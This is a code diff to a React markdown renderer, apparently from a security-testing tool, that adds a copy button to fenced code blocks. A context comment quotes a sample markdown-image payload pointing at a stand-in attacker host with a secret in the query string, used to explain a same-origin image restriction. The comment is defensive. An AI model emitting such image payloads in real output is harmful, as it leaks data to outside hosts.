@@ -1,10 +1,13 @@
 "use client";
 
-import { ImageOff } from "lucide-react";
+import { type ReactNode, useRef, useState } from "react";
+
+import { CheckIcon, CopyIcon, ImageOff } from "lucide-react";
 import ReactMarkdown, { type Components } from "react-markdown";
 import remarkGfm from "remark-gfm";
 
 import { httpHref } from "@/lib/http-href";
+import { copyText } from "@/lib/utils";
 
 // Images in agent and target text are fetched by the operator's browser as soon as
 // they render, so ![x](https://attacker.example/?d=secret) would leak data without
@@ -35,6 +38,34 @@ export function sameOriginImageSrc(src: string | undefined, origin: string | und
     return undefined;
   }
   return url.pathname + url.search + url.hash;
+}
+
+// CodeBlockPre renders a fenced code block with a hover copy button, so commands
+// and PoC snippets in reports/transcripts can be copied exactly as-is.
+function CodeBlockPre({ children }: { children?: ReactNode }) {
+  const preRef = useRef<HTMLPreElement>(null);
+  const [copied, setCopied] = useState(false);
+  return (
+    <div className="group relative">
+      <pre ref={preRef} className="my-1.5 overflow-auto rounded-md bg-muted/70 p-2.5 text-xs leading-relaxed">
+        {children}
+      </pre>
+      <button
+        type="button"
+        aria-label="Copy code"
+        className="absolute right-1.5 top-1.5 rounded-md border border-border bg-background/90 p-1 text-muted-foreground opacity-0 transition-opacity hover:text-foreground focus:opacity-100 group-hover:opacity-100"
+        onClick={async () => {
+          const text = preRef.current?.textContent ?? "";
+          if (text && (await copyText(text))) {
+            setCopied(true);
+            setTimeout(() => setCopied(false), 1500);
+          }
+        }}
+      >
+        {copied ? <CheckIcon className="size-3.5" /> : <CopyIcon className="size-3.5" />}
+      </button>
+    </div>
+  );
 }
 
 // Tailwind-styled element overrides (no typography plugin in this project, so we
@@ -80,9 +111,7 @@ const components: Components = {
   blockquote: ({ node, ...p }) => (
     <blockquote className="my-1 border-l-2 border-border pl-2.5 text-muted-foreground" {...p} />
   ),
-  pre: ({ node, ...p }) => (
-    <pre className="my-1.5 overflow-auto rounded-md bg-muted/70 p-2.5 text-xs leading-relaxed" {...p} />
-  ),
+  pre: ({ node, ...p }) => <CodeBlockPre {...p} />,
   code: ({ node, className, children, ...rest }) => {
     const block = /language-/.test(className || "");
     return block ? (
